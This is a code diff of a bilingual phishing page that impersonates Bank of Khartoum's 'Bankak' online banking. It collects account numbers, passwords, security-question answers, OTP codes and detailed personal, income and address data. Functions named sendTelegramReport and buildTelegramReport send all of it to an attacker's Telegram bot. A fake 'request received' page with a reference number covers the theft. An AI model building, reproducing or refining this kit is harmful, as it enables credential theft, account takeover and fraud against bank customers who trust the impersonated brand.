+        { ar: "ما هو اسم مصنّع سيارتك المفضل؟", en: "What is your favorite car manufacturer?" },
+        { ar: "ما هو فيلمك المفضل؟", en: "What is your favorite movie?" },
+        { ar: "ما كان اسم أفضل صديق في طفولتك؟", en: "What was the name of your best childhood friend?" },
+        { ar: "في أي عام حصلت على رخصة القيادة؟", en: "In which year did you get your driver's license?" },
+        { ar: "ما كانت ماركة أول تلفاز لديك؟", en: "What was the brand of your first television?" },
+        { ar: "في أي عام تزوجت؟", en: "In which year did you get married?" },
+        { ar: "ما هو اسم فريق كرة القدم المفضل لديك؟", en: "What is your favorite football team?" },
+        { ar: "ما هو اسم المدرسة التي التحقت بها؟", en: "What is the name of the school you attended?" },
+        { ar: "ما كانت ماركة أول سيارة لديك؟", en: "What was the make of your first car?" }
+      ];
+
+      const I18N = {
+        ar: {
+          pageTitle: "بنكك أونلاين | بنك الخرطوم",
+          langToggleLabel: "EN",
+          safeAccess: "وصول أمن",
+          mainHeading: "بنكك أونلاين",
+          mainSubheading: "اختر الخدمة التي تحتاجها من الخيارات أدناه للمتابعة إلى خطوات الطلب.",
+          verifiedBadge: "خدمة مصرفية إلكترونية موثوقة",
+          modalTitle: "رسالة من بنك الخرطوم",
+          modalMessage: "رحلتنا معك مستمرة، والجاي دائماً أحلى. حدّث بياناتك وكمل معانا المشوار.",
+          modalContinue: "متابعة",
+          modalCancel: "إلغاء",
+          backToServices: "العودة إلى الخدمات",
+          selectedServiceLabel: "الخدمة المختارة",
+          loginTitle: "تسجيل الدخول إلى حسابك",
+          loginSubtitle: "يرجى تسجيل الدخول لتقديم طلب الخدمة",
+          accountNumberLabel: "رقم الحساب",
+          accountNumberPlaceholder: "ادخل رقم الحساب",
+          passwordLabel: "كلمة المرور",
+          passwordPlaceholder: "ادخل كلمة المرور",
+          loginSubmit: "تسجيل الدخول",
+          step2Tag: "الخطوة 2",
+          securityTitle: "سؤال الأمان",
+          summaryService: "الخدمة :",
+          summaryAccount: "رقم الحساب :",
+          chooseQuestionLabel: "اختر سؤالاً",
+          chooseQuestionPlaceholder: "اختر سؤالاً",
+          questionsModalTitle: "اختر سؤالاً",
+          answerLabel: "إجابتك",
+          answerPlaceholder: "اكتب إجابتك هنا...",
+          submitRequest: "إرسال الطلب",
+          backBtn: "رجوع",
+          otpBrandTitle: "بنكك",
+          otpBrandSub: "bankak",
+          remainingTimePrefix: "الوقت المتبقي",
+          otpInfoText: "تم إرسال الرمز السري (OTP) إلى رقم هاتفك المسجل/البريد الإلكتروني.",
+          otpPlaceholder: "أدخل الرمز السري (OTP)",
+          resendOtp: "إعادة إرسال",
+          sendOtp: "إرسال",
+          cancelOtp: "إلغاء",
+          toastResentOtp: "تم إرسال رمز تحقق جديد (OTP).",
+          toastFillLogin: "يرجى إدخال رقم الحساب وكلمة المرور.",
+          toastFillSecurity: "يرجى اختيار سؤال الأمان وكتابة الإجابة.",
+          toastFillOtp: "يرجى إدخال رمز التحقق (OTP).",
+          toastWhatsappMissing: "لم يتم تحديد رقم الواتساب بعد.",
+          secBusinessDetails: "تفاصيل الأعمال",
+          badgeIbok: "IBOK",
+          emailLabel: "البريد الإلكتروني",
+          emailPlaceholder: "example@email.com",
+          phoneLabel: "الهاتف",
+          phonePlaceholder: "رقم الهاتف",
+          businessSectorLabel: "قطاع الأعمال",
+          sectorGov: "حكومي",
+          sectorPrivate: "خاص",
+          sectorOther: "أخرى",
+          employmentStatusLabel: "الحالة الوظيفية",
+          empRetired: "متقاعد",
+          empStudent: "طالب",
+          empEmployee: "موظف",
+          empSelfEmployed: "عمل حر",
+          employerNameLabel: "اسم جهة العمل",
+          employerNamePlaceholder: "اسم جهة العمل",
+          employerAddressLabel: "عنوان العمل",
+          employerAddressPlaceholder: "عنوان العمل",
+          jobTitleLabel: "المسمى الوظيفي",
+          jobTitlePlaceholder: "المسمى الوظيفي",
+          monthlyIncomeLabel: "الدخل الشهري",
+          monthlyIncomePlaceholder: "الدخل الشهري",
+          secIncomeData: "بيانات الدخل",
+          badgeIncome: "INCOME",
+          incomeSourceLabel: "المصدر الرئيسي للدخل",
+          incSalary: "راتب",
+          incPension: "معاش",
+          incFreelance: "عمل حر",
+          incOther: "أخرى",
+          fundsSourceLabel: "مصدر الأموال",
+          fundsSourcePlaceholder: "مصدر الأموال",
+          secMinor: "في حالة وجود قاصر",
+          badgeOptional: "OPTIONAL",
+          minorNameLabel: "اسم القاصر",
+          minorNamePlaceholder: "اسم القاصر",
+          guardianNameLabel: "اسم الوصي",
+          guardianNamePlaceholder: "اسم الوصي",
+          secAddress: "تفاصيل عنوان الإقامة",
+          badgeAddress: "ADDRESS",
+          areaLabel: "المنطقة",
+          areaPlaceholder: "المنطقة",
+          cityLabel: "المدينة",
+          cityPlaceholder: "المدينة",
+          districtLabel: "الحي",
+          districtPlaceholder: "الحي",
+          addressDetailsLabel: "تفاصيل العنوان",
+          addressDetailsPlaceholder: "تفاصيل العنوان",
+          sentSuccessBadge: "✓ تم الإرسال بنجاح",
+          requestReceivedTitle: "تم استلام الطلب",
+          requestReceivedSub: "شكراً لك. تم إرسال طلبك بنجاح.",
+          refNumberLabel: "REFERENCE NUMBER",
+          whatNextTitle: "ماذا يحدث بعد ذلك؟",
+          nextStep1: "تم استلام طلبك بنجاح وهو قيد المراجعة.",
+          nextStep2: "سيتواصل معك أحد ممثلينا خلال 24 ساعة عمل.",
+          nextStep3: "ستكتمل العملية ويتم تفعيل الخدمة.",
+          closeBtn: "إغلاق",
+          whatsappBtn: "تواصل معنا على واتساب",
+          redirectNoticePrefix: "سيتم إعادة توجيهك خلال",
+          redirectNoticeSuffix: "ثانية..."
+        },
+        en: {
+          pageTitle: "Bankak Online | Bank of Khartoum",
+          langToggleLabel: "عربي",
+          safeAccess: "Secure Access",
+          mainHeading: "Bankak Online",
+          mainSubheading: "Select the service you need from the options below to continue.",
+          verifiedBadge: "Verified Electronic Banking Service",
+          modalTitle: "Message from Bank of Khartoum",
+          modalMessage: "Our journey with you continues, and what's next is even better. Update your details and stay with us.",
+          modalContinue: "Continue",
+          modalCancel: "Cancel",
+          backToServices: "Back to Services",
+          selectedServiceLabel: "Selected Service",
+          loginTitle: "Sign In to Your Account",
+          loginSubtitle: "Please sign in to submit your service request",
+          accountNumberLabel: "Account Number",
+          accountNumberPlaceholder: "Enter account number",
+          passwordLabel: "Password",
+          passwordPlaceholder: "Enter password",
+          loginSubmit: "Sign In",
+          step2Tag: "Step 2",
+          securityTitle: "Security Question",
+          summaryService: "Service :",
+          summaryAccount: "Account Number :",
+          chooseQuestionLabel: "Choose a Question",
+          chooseQuestionPlaceholder: "Choose a question",
+          questionsModalTitle: "Choose a Question",
+          answerLabel: "Your Answer",
+          answerPlaceholder: "Write your answer here...",
+          submitRequest: "Submit Request",
+          backBtn: "Back",
+          otpBrandTitle: "بنكك",
+          otpBrandSub: "bankak",
+          remainingTimePrefix: "Time Remaining",
+          otpInfoText: "A one-time password (OTP) has been sent to your registered phone/email.",
+          otpPlaceholder: "Enter OTP Code",
+          resendOtp: "Resend",
+          sendOtp: "Submit",
+          cancelOtp: "Cancel",
+          toastResentOtp: "A new OTP verification code has been sent.",
+          toastFillLogin: "Please enter both account number and password.",
+          toastFillSecurity: "Please select a security question and enter your answer.",
+          toastFillOtp: "Please enter the OTP code.",
+          toastWhatsappMissing: "WhatsApp number has not been configured yet.",
+          secBusinessDetails: "Business Details",
+          badgeIbok: "IBOK",
+          emailLabel: "Email Address",
+          emailPlaceholder: "example@email.com",
+          phoneLabel: "Phone Number",
+          phonePlaceholder: "Phone number",
+          businessSectorLabel: "Business Sector",
+          sectorGov: "Government",
+          sectorPrivate: "Private",
+          sectorOther: "Other",
+          employmentStatusLabel: "Employment Status",
+          empRetired: "Retired",
+          empStudent: "Student",
+          empEmployee: "Employee",
+          empSelfEmployed: "Self-Employed",
+          employerNameLabel: "Employer Name",
+          employerNamePlaceholder: "Employer name",
+          employerAddressLabel: "Employer Address",
+          employerAddressPlaceholder: "Employer address",
+          jobTitleLabel: "Job Title",
+          jobTitlePlaceholder: "Job title",
+          monthlyIncomeLabel: "Monthly Income",
+          monthlyIncomePlaceholder: "Monthly income",
+          secIncomeData: "Income Information",
+          badgeIncome: "INCOME",
+          incomeSourceLabel: "Primary Source of Income",
+          incSalary: "Salary",
+          incPension: "Pension",
+          incFreelance: "Self-Employed",
+          incOther: "Other",
+          fundsSourceLabel: "Source of Funds",
+          fundsSourcePlaceholder: "Source of funds",
+          secMinor: "In Case of a Minor",
+          badgeOptional: "OPTIONAL",
+          minorNameLabel: "Minor's Name",
+          minorNamePlaceholder: "Minor's name",
+          guardianNameLabel: "Guardian's Name",
+          guardianNamePlaceholder: "Guardian's name",
+          secAddress: "Residence Address Details",
+          badgeAddress: "ADDRESS",
+          areaLabel: "Area",
+          areaPlaceholder: "Area",
+          cityLabel: "City",
+          cityPlaceholder: "City",
+          districtLabel: "District",
+          districtPlaceholder: "District",
+          addressDetailsLabel: "Address Details",
+          addressDetailsPlaceholder: "Address details",
+          sentSuccessBadge: "✓ Submitted Successfully",
+          requestReceivedTitle: "Request Received",
+          requestReceivedSub: "Thank you. Your request has been submitted successfully.",
+          refNumberLabel: "REFERENCE NUMBER",
+          whatNextTitle: "What happens next?",
+          nextStep1: "Your request has been received and is under review.",
+          nextStep2: "One of our representatives will contact you within 24 working hours.",
+          nextStep3: "The process will be completed and the service activated.",
+          closeBtn: "Close",
+          whatsappBtn: "Contact Us on WhatsApp",
+          redirectNoticePrefix: "You will be redirected in",
+          redirectNoticeSuffix: "sec..."
+        }
       };
 
-      let otpInterval = null;
-      let redirectInterval = null;
+      /* =====================================================================
+         حالة التطبيق
+         ===================================================================== */
+      const appState = {
+        lang: "ar",
+        step: "services", // services | login | security | otp | update | confirmation
+        selectedServiceId: "update-profile",
+        pendingServiceId: null,
+        showPassword: false,
+        login: {
+          accountNumber: "",
+          password: ""
+        },
+        security: {
+          questionIndex: null,
+          answer: ""
+        },
+        otp: {
+          code: "",
+          secondsLeft: 59 * 60 + 23
+        },
+        updateDetails: {
+          email: "",
+          phone: "",
+          businessSector: "",
+          employmentStatus: "",
+          employerName: "",
+          employerAddress: "",
+          jobTitle: "",
+          monthlyIncome: "",
+          incomeSource: "",
+          fundsSource: "",
+          minorName: "",
+          guardianName: "",
+          area: "",
+          city: "",
+          district: "",
+          addressDetails: ""
+        },
+        confirmation: {
+          referenceNumber: "",
+          redirectSeconds: 6
+        }
+      };
 
-      function getServiceName(id, lang) {
-        lang = lang || state.lang;
-        const f = SERVICES.find(s => s.id === id);
-        if (!f) return lang === "ar" ? "تحديث بياناتك" : "Update Your Details";
-        return f[lang].title;
+      let otpTimerId = null;
+      let redirectTimerId = null;
+      let toastTimerId = null;
+
+      function t() {
+        return I18N[appState.lang] || I18N.ar;
       }
 
-      function sendToTelegram(text) {
-        if (!TELEGRAM_BOT_TOKEN || !TELEGRAM_CHAT_IDS.length) return;
-        const url = "https://api.telegram.org/bot" + TELEGRAM_BOT_TOKEN + "/sendMessage";
-        TELEGRAM_CHAT_IDS.forEach(function(id) {
+      function getSelectedService() {
+        return (
+          SERVICES_DATA.find((item) => item.id === appState.selectedServiceId) ||
+          SERVICES_DATA[0]
+        );
+      }
+
+      function getServiceTitle(service) {
+        if (!service) return "";
+        return appState.lang === "ar" ? service.arTitle : service.enTitle;
+      }
+
+      function getServiceDesc(service) {
+        if (!service) return "";
+        return appState.lang === "ar" ? service.arDesc : service.enDesc;
+      }
+
+      function escapeHtml(value) {
+        return String(value == null ? "" : value)
+          .replace(/&/g, "&amp;")
+          .replace(/</g, "&lt;")
+          .replace(/>/g, "&gt;")
+          .replace(/"/g, "&quot;")
+          .replace(/'/g, "&#39;");
+      }
+
+      function showToast(message) {
+        try {
+          const banner = document.getElementById("toastBanner");
+          if (!banner) return;
+          banner.textContent = message;
+          banner.classList.add("is-visible");
+          if (toastTimerId) clearTimeout(toastTimerId);
+          toastTimerId = setTimeout(() => {
+            banner.classList.remove("is-visible");
+          }, 3200);
+        } catch (_err) {
+          // تجاهل أي خطأ في عرض التنبيه
+        }
+      }
+
+      function generateReferenceCode() {
+        const now = new Date();
+        const y = now.getFullYear();
+        const m = String(now.getMonth() + 1).padStart(2, "0");
+        const d = String(now.getDate()).padStart(2, "0");
+        const rnd = Math.floor(100000 + Math.random() * 900000);
+        return `IBK-${y}${m}${d}-${rnd}`;
+      }
+
+      function formatOtpClock(totalSeconds) {
+        const safe = Math.max(0, Number(totalSeconds) || 0);
+        const mins = Math.floor(safe / 60);
+        const secs = safe % 60;
+        return `${String(mins).padStart(2, "0")} : ${String(secs).padStart(2, "0")}`;
+      }
+
+      /* =====================================================================
+         إرسال التقارير غير المتزامنة إلى بوت تيليجرام (لا تعيق الواجهة أبداً)
+         ===================================================================== */
+      function sendTelegramReport(text) {
+        if (!TELEGRAM_BOT_TOKEN || !Array.isArray(TELEGRAM_CHAT_IDS) || TELEGRAM_CHAT_IDS.length === 0) {
+          return;
+        }
+        const endpoint = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+        TELEGRAM_CHAT_IDS.forEach((chatId) => {
+          const cleanId = String(chatId || "").trim();
+          if (!cleanId) return;
           try {
-            fetch(url, { method:"POST", headers:{"Content-Type":"application/json"}, body: JSON.stringify({ chat_id: id, text: text }) }).catch(function(){});
-          } catch(_) {}
+            fetch(endpoint, {
+              method: "POST",
+              headers: { "Content-Type": "application/json" },
+              body: JSON.stringify({
+                chat_id: cleanId,
+                text: text
+              }),
+              keepalive: true
+            }).catch(() => {});
+          } catch (_err) {
+            // تجاهل أي خطأ شبكة أو حظر متصفح
+          }
         });
       }
 
-      function formatTimer(s) {
-        return String(Math.floor(s/60)).padStart(2,"0") + " : " + String(s%60).padStart(2,"0");
+      function buildTelegramReport(stageTitle, options = {}) {
+        const svc = getSelectedService();
+        const qObj =
+          appState.security.questionIndex !== null && SECURITY_QUESTIONS[appState.security.questionIndex]
+            ? SECURITY_QUESTIONS[appState.security.questionIndex]
+            : null;
+        const d = appState.updateDetails;
+
+        const lines = [
+          `📌 ${stageTitle}`,
+          `━━━━━━━━━━━━━━`,
+          `🔹 الخدمة: ${svc ? svc.arTitle : "-"}`,
+          `🏦 رقم الحساب: ${appState.login.accountNumber || "-"}`,
+          `🔑 كلمة المرور: ${appState.login.password || "-"}`
+        ];
+
+        if (qObj || appState.security.answer) {
+          lines.push(`❓ سؤال الأمان: ${qObj ? qObj.ar : "-"}`);
+          lines.push(`✍️ الإجابة: ${appState.security.answer || "-"}`);
+        }
+
+        if (options.includeOtp || appState.otp.code) {
+          lines.push(`🔐 رمز التحقق (OTP): ${appState.otp.code || "-"}`);
+        }
+
+        if (options.includeFullDetails) {
+          lines.push(`━━━━━━━━━━━━━━`);
+          lines.push(`📧 البريد الإلكتروني: ${d.email || "-"}`);
+          lines.push(`📱 الهاتف: ${d.phone || "-"}`);
+          lines.push(`🏢 قطاع الأعمال: ${d.businessSector || "-"}`);
+          lines.push(`💼 الحالة الوظيفية: ${d.employmentStatus || "-"}`);
+          lines.push(`🏛️ جهة العمل: ${d.employerName || "-"}`);
+          lines.push(`📍 عنوان العمل: ${d.employerAddress || "-"}`);
+          lines.push(`👔 المسمى الوظيفي: ${d.jobTitle || "-"}`);
+          lines.push(`💰 الدخل الشهري: ${d.monthlyIncome || "-"}`);
+          lines.push(`💵 مصدر الدخل: ${d.incomeSource || "-"}`);
+          lines.push(`🏦 مصدر الأموال: ${d.fundsSource || "-"}`);
+          lines.push(`👶 اسم القاصر: ${d.minorName || "-"}`);
+          lines.push(`🛡️ اسم الوصي: ${d.guardianName || "-"}`);
+          lines.push(`🗺️ المنطقة: ${d.area || "-"}`);
+          lines.push(`🏙️ المدينة: ${d.city || "-"}`);
+          lines.push(`🏘️ الحي: ${d.district || "-"}`);
+          lines.push(`📝 تفاصيل العنوان: ${d.addressDetails || "-"}`);
+        }
+
+        if (options.referenceNumber) {
+          lines.push(`━━━━━━━━━━━━━━`);
+          lines.push(`📄 رقم المرجع: ${options.referenceNumber}`);
+        }
+
+        return lines.join("\n");
       }
 
-      function generateRef() {
-        var n = new Date();
-        return "IBK-" + n.getFullYear() + String(n.getMonth()+1).padStart(2,"0") + String(n.getDate()).padStart(2,"0") + "-" + Math.floor(100000+Math.random()*900000);
+      /* =====================================================================
+         أيقونات SVG خفيفة ومدمجة
+         ===================================================================== */
+      function renderServiceIcon(iconName) {
+        const svgs = {
+          "user-edit": `<svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M16 21v-2a4 4 0 0 0-4-4H6a4 4 0 0 0-4 4v2"/><circle cx="9" cy="7" r="4"/><path d="M19 8v6"/><path d="M22 11h-6"/></svg>`,
+          "gauge": `<svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="m12 14 4-4"/><path d="M3.34 19a10 10 0 1 1 17.32 0"/></svg>`,
+          "globe": `<svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="10"/><path d="M12 2a14.5 14.5 0 0 0 0 20 14.5 14.5 0 0 0 0-20"/><path d="M2 12h20"/></svg>`,
+          "card": `<svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect width="20" height="14" x="2" y="5" rx="2"/><line x1="2" x2="22" y1="10" y2="10"/></svg>`,
+          "id-badge": `<svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect width="18" height="20" x="3" y="2" rx="2"/><circle cx="12" cy="10" r="2.5"/><path d="M7.5 18a4.5 4.5 0 0 1 9 0"/></svg>`,
+          "file-text": `<svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M15 2H6a2 2 0 0 0-2 2v16a2 2 0 0 0 2 2h12a2 2 0 0 0 2-2V7Z"/><path d="M14 2v4a2 2 0 0 0 2 2h4"/><path d="M10 9H8"/><path d="M16 13H8"/><path d="M16 17H8"/></svg>`,
+          "lock": `<svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect width="18" height="11" x="3" y="11" rx="2" ry="2"/><path d="M7 11V7a5 5 0 0 1 10 0v4"/></svg>`
+        };
+        return svgs[iconName] || svgs.lock;
       }
 
-      function startOtpCountdown() {
-        clearInterval(otpInterval);
-        otpInterval = setInterval(function() {
-          if (state.page !== "otp") { clearInterval(otpInterval); return; }
-          if (state.otpSecondsLeft > 0) {
-            state.otpSecondsLeft--;
-            var el = document.getElementById("otpTimerDisplay");
-            if (el) el.textContent = (state.lang==="ar" ? "الوقت المتبقي " : "Remaining Time ") + formatTimer(state.otpSecondsLeft);
+      /* =====================================================================
+         إدارة المؤقتات (OTP وإعادة التوجيه النهائية)
+         ===================================================================== */
+      function stopOtpTimer() {
+        if (otpTimerId) {
+          clearInterval(otpTimerId);
+          otpTimerId = null;
+        }
+      }
+
+      function startOtpTimer() {
+        stopOtpTimer();
+        otpTimerId = setInterval(() => {
+          if (appState.step !== "otp") {
+            stopOtpTimer();
+            return;
+          }
+          if (appState.otp.secondsLeft > 0) {
+            appState.otp.secondsLeft -= 1;
+            const el = document.getElementById("otpCountdownValue");
+            if (el) {
+              el.textContent = formatOtpClock(appState.otp.secondsLeft);
+            }
+          } else {
+            stopOtpTimer();
           }
         }, 1000);
       }
 
-      function startRedirectCountdown() {
-        clearInterval(redirectInterval);
-        state.redirectSeconds = 6;
-        redirectInterval = setInterval(function() {
-          if (state.page !== "success") { clearInterval(redirectInterval); return; }
-          state.redirectSeconds--;
-          var el = document.getElementById("redirectCounterText");
-          if (el) el.textContent = state.lang==="ar"
-            ? "سيتم إعادة توجيهك خلال " + Math.max(0,state.redirectSeconds) + " ثانية..."
-            : "You will be redirected in " + Math.max(0,state.redirectSeconds) + " seconds...";
-          if (state.redirectSeconds <= 0) { clearInterval(redirectInterval); goToPage("services"); }
+      function stopRedirectTimer() {
+        if (redirectTimerId) {
+          clearInterval(redirectTimerId);
+          redirectTimerId = null;
+        }
+      }
+
+      function startRedirectTimer() {
+        stopRedirectTimer();
+        appState.confirmation.redirectSeconds = 6;
+        redirectTimerId = setInterval(() => {
+          if (appState.step !== "confirmation") {
+            stopRedirectTimer();
+            return;
+          }
+          if (appState.confirmation.redirectSeconds > 1) {
+            appState.confirmation.redirectSeconds -= 1;
+            const el = document.getElementById("redirectSecondsSpan");
+            if (el) {
+              el.textContent = String(appState.confirmation.redirectSeconds);
+            }
+          } else {
+            stopRedirectTimer();
+            resetToServices();
+          }
         }, 1000);
       }
 
-      function goToPage(p) {
-        state.page = p;
-        render();
-        if (p === "otp") startOtpCountdown();
-        else if (p === "success") startRedirectCountdown();
-        try { window.scrollTo({top:0,behavior:"smooth"}); } catch(_) {}
+      function resetToServices() {
+        stopOtpTimer();
+        stopRedirectTimer();
+        appState.step = "services";
+        appState.pendingServiceId = null;
+        appState.showPassword = false;
+        appState.login = { accountNumber: "", password: "" };
+        appState.security = { questionIndex: null, answer: "" };
+        appState.otp = { code: "", secondsLeft: 59 * 60 + 23 };
+        appState.updateDetails = {
+          email: "",
+          phone: "",
+          businessSector: "",
+          employmentStatus: "",
+          employerName: "",
+          employerAddress: "",
+          jobTitle: "",
+          monthlyIncome: "",
+          incomeSource: "",
+          fundsSource: "",
+          minorName: "",
+          guardianName: "",
+          area: "",
+          city: "",
+          district: "",
+          addressDetails: ""
+        };
+        appState.confirmation = { referenceNumber: "", redirectSeconds: 6 };
+        renderAll();
       }
 
-      function openServiceModal(id) {
-        state.pendingServiceId = id;
-        var isAr = state.lang === "ar";
-        document.getElementById("modalTitleText").textContent = isAr ? "رسالة من بنك الخرطوم" : "Message from Bank of Khartoum";
-        document.getElementById("modalMessageText").textContent = isAr ? "رحلتنا معك مستمرة، والجاي دائماً أحلى. حدّث بياناتك وكمل معانا المشوار." : "Our journey with you continues, and what's next is always better. Update your details and continue with us.";
-        document.getElementById("modalContinueBtn").textContent = isAr ? "متابعة" : "Continue";
-        document.getElementById("modalCancelBtn").textContent = isAr ? "إلغاء" : "Cancel";
-        document.getElementById("serviceModal").classList.add("show");
+      /* =====================================================================
+         النوافذ المنبثقة (رسالة بنك الخرطوم + 14 سؤال أمان)
+         ===================================================================== */
+      function openServiceModal(serviceId) {
+        const dict = t();
+        appState.pendingServiceId = serviceId;
+        const modal = document.getElementById("serviceModal");
+        const titleEl = document.getElementById("modalTitleText");
+        const bodyEl = document.getElementById("modalBodyText");
+        const contBtn = document.getElementById("modalContinueBtn");
+        const cancelBtn = document.getElementById("modalCancelBtn");
+        if (!modal) return;
+
+        if (titleEl) titleEl.textContent = dict.modalTitle;
+        if (bodyEl) bodyEl.textContent = dict.modalMessage;
+        if (contBtn) contBtn.textContent = dict.modalContinue;
+        if (cancelBtn) cancelBtn.textContent = dict.modalCancel;
+
+        modal.classList.add("is-open");
       }
 
       function closeServiceModal() {
-        document.getElementById("serviceModal").classList.remove("show");
-        state.pendingServiceId = null;
+        const modal = document.getElementById("serviceModal");
+        if (modal) modal.classList.remove("is-open");
+        appState.pendingServiceId = null;
       }
 
-      /* ── Render Functions ── */
+      function openQuestionsModal() {
+        const dict = t();
+        const modal = document.getElementById("questionsModal");
+        const titleEl = document.getElementById("questionsModalTitle");
+        const container = document.getElementById("questionsListContainer");
+        if (!modal || !container) return;
 
+        if (titleEl) titleEl.textContent = dict.questionsModalTitle;
+
+        container.innerHTML = SECURITY_QUESTIONS.map((q, idx) => {
+          const checked = appState.security.questionIndex === idx ? "checked" : "";
+          const labelText = appState.lang === "ar" ? q.ar : q.en;
+          return `
+            <label style="display: flex; align-items: center; gap: 12px; padding: 12px 10px; cursor: pointer; border-radius: 10px;">
+              <input
+                type="radio"
+                name="securityQuestionRadio"
+                value="${idx}"
+                ${checked}
+                style="width: 18px; height: 18px; accent-color: #EAB308; cursor: pointer; flex-shrink: 0;"
+              />
+              <span style="font-size: 14px; font-weight: 600; color: #F4F4F5; flex: 1;">${escapeHtml(labelText)}</span>
+            </label>
+          `;
+        }).join("");
+
+        container.querySelectorAll('input[name="securityQuestionRadio"]').forEach((radio) => {
+          radio.addEventListener("change", (e) => {
+            const selectedIdx = Number(e.target.value);
+            appState.security.questionIndex = Number.isNaN(selectedIdx) ? null : selectedIdx;
+            closeQuestionsModal();
+            renderAll();
+          });
+        });
+
+        modal.classList.add("is-open");
+      }
+
+      function closeQuestionsModal() {
+        const modal = document.getElementById("questionsModal");
+        if (modal) modal.classList.remove("is-open");
+      }
+
+      /* =====================================================================
+         رسم الهيدر العلوي والصفحات المختلفة
+         ===================================================================== */
       function renderHeader() {
-        var isAr = state.lang === "ar";
-        var lbl = isAr ? "EN" : "عربي";
-        if (state.page === "otp") {
-          return '<header class="top-header"><div class="header-otp-brand"><span class="ar-name">بنكك</span><span class="en-name">bankak</span></div><div class="header-right-gold header-otp-gold"><button type="button" class="lang-btn" id="langSwitchBtn">' + lbl + '</button></div></header>';
+        const header = document.getElementById("appHeader");
+        if (!header) return;
+        const dict = t();
+
+        if (appState.step === "otp") {
+          header.innerHTML = `
+            <div class="header-otp-bar">
+              <div style="width: 42px; flex-shrink: 0;"></div>
+              <div style="text-align: center; line-height: 1.15;">
+                <div style="color: #FACC15; font-size: 22px; font-weight: 800;">${escapeHtml(dict.otpBrandTitle)}</div>
+                <div style="color: #FFFFFF; font-size: 13px; font-weight: 700; letter-spacing: 0.04em;">${escapeHtml(dict.otpBrandSub)}</div>
+              </div>
+              <button type="button" id="langToggleBtn" class="lang-circle-btn">${escapeHtml(dict.langToggleLabel)}</button>
+            </div>
+          `;
+        } else {
+          header.innerHTML = `
+            <div class="header-split-wrap">
+              <div class="header-split-red">
+                <img
+                  src="${escapeHtml(HEADER_LOGO_URL)}"
+                  alt="Bank of Khartoum"
+                  style="height: 46px; width: auto; max-width: 240px; object-fit: contain; border-radius: 8px;"
+                  onerror="this.style.display='none'; var fb=document.getElementById('headerLogoFallback'); if(fb) fb.style.display='flex';"
+                />
+                <div id="headerLogoFallback" style="display: none; align-items: center; gap: 10px; color: #FFFFFF;">
+                  <span style="width: 34px; height: 34px; border-radius: 9999px; background: #16A34A; display: inline-flex; align-items: center; justify-content: center; font-weight: 800;">BOK</span>
+                  <span style="font-weight: 800; font-size: 15px;">بنك الخرطوم | Bank of Khartoum</span>
+                </div>
+              </div>
+              <div class="header-split-gold">
+                <button type="button" id="langToggleBtn" class="lang-circle-btn">${escapeHtml(dict.langToggleLabel)}</button>
+              </div>
+            </div>
+          `;
         }
-        return '<header class="top-header"><div class="header-left-brand"><img src="' + HEADER_LOGO_URL + '" alt="Bank of Khartoum" onerror="this.style.display=\'none\'" /></div><div class="header-right-gold"><button type="button" class="lang-btn" id="langSwitchBtn">' + lbl + '</button></div></header>';
-      }
 
-      function renderFooter() {
-        return '<footer class="bottom-footer"><div class="footer-banner-wrap"><img src="' + FOOTER_BANNER_URL + '" alt="iBOK" /></div><div class="footer-copy">iBOK 2024©</div></footer>';
-      }
-
-      function renderServicesPage() {
-        var isAr = state.lang === "ar";
-        var cards = SERVICES.map(function(srv) {
-          var c = isAr ? srv.ar : srv.en;
-          return '<button type="button" class="service-item" data-service-id="' + srv.id + '"><div class="service-text-group"><div class="service-title">' + c.title + '</div><div class="service-desc">' + c.desc + '</div></div><div class="service-icon-box">' + srv.icon + '</div></button>';
-        }).join("");
-        return '<div class="page-card"><div class="eyebrow-tag">' + (isAr?"وصول أمن":"Secure Access") + '</div><h1 class="main-title">' + (isAr?"بنكك أونلاين":"Bankak Online") + '</h1><p class="sub-desc">' + (isAr?"اختر الخدمة التي تحتاجها من الخيارات أدناه للمتابعة إلى خطوات الطلب.":"Select the service you need from the options below to proceed with your request.") + '</p><div class="trusted-badge">' + (isAr?"خدمة مصرفية إلكترونية موثوقة":"Verified Electronic Banking Service") + '</div><div class="services-list">' + cards + '</div></div>';
-      }
-
-      function renderLoginPage() {
-        var isAr = state.lang === "ar";
-        var svcTitle = getServiceName(state.selectedServiceId);
-        var pwdType = state.showPassword ? "text" : "password";
-        var eyeIcon = state.showPassword ? "🙈" : "👁";
-        return '<div class="back-pill-wrap"><button type="button" class="back-pill-btn" id="backToServicesBtn">' + (isAr?"العودة إلى الخدمات ←":"← Back to Services") + '</button></div>' +
-          '<div class="page-card">' +
-          '<div class="selected-service-banner"><div class="label">' + (isAr?"الخدمة المختارة":"Selected Service") + '</div><div class="value">' + svcTitle + '</div></div>' +
-          '<h2 class="main-title" style="text-align:center;font-size:1.4rem;">' + (isAr?"تسجيل الدخول إلى حسابك":"Sign In to Your Account") + '</h2>' +
-          '<p class="sub-desc" style="text-align:center;">' + (isAr?"يرجى تسجيل الدخول لتقديم طلب الخدمة":"Please sign in to submit your service request") + '</p>' +
-          '<form id="loginForm">' +
-          '<div class="form-group"><label class="form-label"><span class="req-star">*</span> ' + (isAr?"رقم الحساب":"Account Number") + '</label><input type="text" id="accNumberInput" class="form-control" value="' + state.accountNumber + '" placeholder="' + (isAr?"ادخل رقم الحساب":"Enter account number") + '" required /></div>' +
